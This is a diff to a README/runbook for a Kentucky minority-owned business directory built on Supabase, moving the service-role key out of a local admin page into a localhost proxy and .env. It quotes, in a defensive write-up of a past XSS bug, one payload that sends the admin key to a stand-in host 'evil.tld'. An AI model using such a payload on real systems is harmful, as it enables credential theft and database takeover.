@@ -54,6 +54,7 @@ The_Peoples_Ledger/
 ├── index.html                  # Main directory page (served by GitHub Pages)
 ├── about.html                  # About page with live business count
 ├── admin.html                  # Local-only moderation tool (GITIGNORED)
+├── admin_server.py             # Serves admin.html on 127.0.0.1 and adds the secret key to its calls
 ├── CNAME                       # thepeoplesledger.net
 ├── README.md                   # Project overview + runbook (committed)
 ├── .gitignore                  # Excludes .env, admin.html, data/, backups/
@@ -136,7 +137,7 @@ The_Peoples_Ledger/
     └── .vscode/settings.json
 ```
 
-**admin.html is gitignored** — runs locally only, holds the service-role key, never deployed.
+**admin.html is gitignored** — runs locally only through `admin_server.py`, never deployed. Since December 2026 it holds no key: the launcher adds the secret key to each call.
 
 **Gitignoring it is necessary but not sufficient.** It stops the service-role key leaking *through the repo*; it does nothing to stop script *executing inside the page*, and "runs locally" is no protection — the browser rendering admin.html has the key in scope and full network access to Supabase. Until July 2026, `s.business_name` was interpolated raw into `innerHTML` in the submission list (`renderList`) and the detail panel (`selectSubmission`), while every other field already went through `escapeHtml()` via `field()`. Business names come from anonymous submitters through index.html, and the pending list renders on dashboard load — **before** any approve/reject decision — so a business named `<img src=x onerror="fetch('https://evil.tld/?k='+SUPABASE_ADMIN_KEY)">` would exfiltrate the service-role key just from opening the queue. Manual moderation cannot mitigate this: reviewing a submission requires rendering it.
 
@@ -240,7 +241,7 @@ POST to /rest/v1/submissions
   submission_type: "new" OR "update"
   status: "pending"
         ↓
-Joe opens admin.html locally
+Joe runs python admin_server.py (opens the admin page)
         ↓
 Admin reads /rest/v1/submissions (all statuses, ordered by submitted_at desc)
         ↓
@@ -260,7 +261,7 @@ Admin reads /rest/v1/submissions (all statuses, ordered by submitted_at desc)
   PATCH submissions set status = "approved"
 ```
 
-**Windows notification on new pending submissions (Sept 2026).** The "PeoplesLedger Pending Alert" scheduled task runs `notify_pending.ps1` every 10 minutes and at logon. It asks Supabase for pending submissions only and shows one Windows notification per newly seen submission; clicking it opens admin.html. Already-announced IDs are kept in `data/.notify_pending_state.json`, and errors go to `data/notify_pending.log`. It reads the service-role key from admin.html, like `backup_supabase.py`. It only runs while you're logged in and doesn't wake the PC. `install_pending_alert.ps1` creates the task (`-Minutes N` changes the interval, `-Uninstall` removes it), and `notify_pending.ps1 -Test` shows a sample notification.
+**Windows notification on new pending submissions (Sept 2026).** The "PeoplesLedger Pending Alert" scheduled task runs `notify_pending.ps1` every 10 minutes and at logon. It asks Supabase for pending submissions only and shows one Windows notification per newly seen submission; clicking it opens the admin page (it starts `admin_server.py` in the background first). Already-announced IDs are kept in `data/.notify_pending_state.json`, and errors go to `data/notify_pending.log`. It reads the service-role key from `.env`, like `backup_supabase.py`. It only runs while you're logged in and doesn't wake the PC. `install_pending_alert.ps1` creates the task (`-Minutes N` changes the interval, `-Uninstall` removes it), and `notify_pending.ps1 -Test` shows a sample notification.
 
 **Update submissions auto-apply to the `businesses` table (since June 2026).** When you approve an update submission, admin.html looks up the business by exact name and PATCHes only the fields that were submitted. Blank fields are ignored. If no exact name match is found, it alerts you to apply the correction manually. Free-text notes are shown in the approval alert for your review but do not auto-apply.
 
@@ -433,7 +434,7 @@ The entire public-facing product lives here. Features:
 Static content page. Pulls live business count from `businesses` table on load (same count fetch as index.html). Contains origin story, stat blocks, and CTA back to directory.
 
 ### admin.html (LOCAL ONLY — NOT IN REPO)
-- No login gate (removed Sept 2026). The old password was a client-side check against a value hardcoded in the same file, so it protected nothing the file's own contents didn't already expose. The file's protection is that it lives only on the desktop and is gitignored; it is gitignored because it holds the service-role key.
+- No login gate (removed Sept 2026). The old password was a client-side check against a value hardcoded in the same file, so it protected nothing the file's own contents didn't already expose. Open it with `python admin_server.py`, not by double-clicking the file. Supabase refuses the new `sb_secret_` key from any browser, so since December 2026 the page holds no key: `admin_server.py` serves it on `http://127.0.0.1:8765/`, forwards its `/rest/v1/` calls to Supabase with the secret key from `.env`, and requires a per-launch token that only the served page receives. The launcher stops itself after 12 idle hours.
 - Loads ALL submissions on open (no status filter — shows pending, approved, rejected together)
 - Filter buttons: All / Pending / Approved / Rejected (client-side filter of loaded data)
 - Left panel: submission list. Right panel: submission detail view
@@ -500,9 +501,9 @@ All scripts load `.env` from the repo root and derive `data/` from their own loc
 | `pipeline/verify_listings.py` | Re-checks old web-lane listings against Google Maps: generic-only "Minority-Owned (general)" tags (re-tagged from Google's owner attribute, else cleared) and websites that point at an article/directory 3+ different businesses share (replaced with the Maps website, else cleared). Strict matching: suffix-stripped names token_sort ≥ 90 (or one 2+-word name contained in the other), Kentucky address, same city. Dry run by default; `--apply` backs up every old value. Searches cached in `data/cache/verify/`. | As needed | SerpApi (1 search per listing) |
 | `pipeline/website_ownership.py` | For listings with no ownership tag and no certification: reads the business's OWN site (home + up to 3 about/story/team pages), finds ownership statements, and asks Claude whether each is about this business. Groups go to `minority_type`; claimed certifications (MBE, WBE, DBE, SDVOSB, ...) go to `self_reported_certification`. A certification counts only if its name is in the quote; "Minority-Owned (general)" only if the quote says minority-owned; the quote must appear on the page. Dry run writes `data/website_ownership_plan.csv`; `--apply` writes exactly that reviewed plan. | As needed | Claude (one call per site with a statement) |
 | `pipeline/view_database.py` | Open a `data/` CSV in D-Tale | As needed | Free |
-| `backup_supabase.py` (repo root) | Dumps `businesses` + `submissions` to `backups/<timestamp>/` as JSON. Paginates at 1000 (PostgREST truncates silently) and exits non-zero on a zero-row dump so a scheduled run cannot fail quietly. Reads URL + service-role key from admin.html. `--prune` reports which backups fall outside retention (last 14 days + the earliest of each month); `--prune --yes` removes them. Since 2026-10-28 every successful backup also prunes automatically; a failed or zero-row backup prunes nothing. | Before any schema/RLS/grant change; daily via Task Scheduler | Free |
+| `backup_supabase.py` (repo root) | Dumps `businesses` + `submissions` to `backups/<timestamp>/` as JSON. Paginates at 1000 (PostgREST truncates silently) and exits non-zero on a zero-row dump so a scheduled run cannot fail quietly. Reads URL + service-role key from `.env` via `pipeline/common.py`. `--prune` reports which backups fall outside retention (last 14 days + the earliest of each month); `--prune --yes` removes them. Since 2026-10-28 every successful backup also prunes automatically; a failed or zero-row backup prunes nothing. | Before any schema/RLS/grant change; daily via Task Scheduler | Free |
 | `install_monthly_links.ps1` (repo root) | Installs the "PeoplesLedger Monthly Link Check" scheduled task: 10:00 on the 1st of each month (StartWhenAvailable), runs `py -3 pipeline\ledger.py monthly` headless, appends to `data/monthly_links.log`. Uses the `py` launcher so a moved Python cannot break it. `-Uninstall` removes it. Created with schtasks.exe because Register-ScheduledTask rejects a hand-built monthly trigger on PowerShell 5.1. | Once (re-run to update) | Free |
-| `notify_pending.ps1` (repo root) | Windows notification when a new submission is pending. Reads the service-role key from admin.html; announced IDs are in `data/.notify_pending_state.json`. `-Test` shows a sample. Installed as a scheduled task by `install_pending_alert.ps1` (`-Uninstall` to remove). | Every 10 min via Task Scheduler | Free |
+| `notify_pending.ps1` (repo root) | Windows notification when a new submission is pending. Reads the service-role key from `.env` and starts `admin_server.py` so the notification link works; announced IDs are in `data/.notify_pending_state.json`. `-Test` shows a sample. Installed as a scheduled task by `install_pending_alert.ps1` (`-Uninstall` to remove). | Every 10 min via Task Scheduler | Free |
 | `pipeline/reconcile_certifications.py` | Lane 2: matches the certifier lists against the live table, backfills `certification_type`, and inserts certified businesses not yet present. Dry-run by default; `--apply` backfills, `--insert-new` also inserts. Matches 85-93 go to a review CSV and are never auto-applied. Needs the service-role key. | As agencies refresh (quarterly) | Free |
 
 **Consolidation note:** `prepare.py` replaces the old `triage` + `clean_ky_businesses.py`; `enrich.py` replaces `categorize_industries.py` + `fill_missing_services.py`; `maintain.py` replaces `check_link_status.py` + `fix_buyblack_urls.py`.
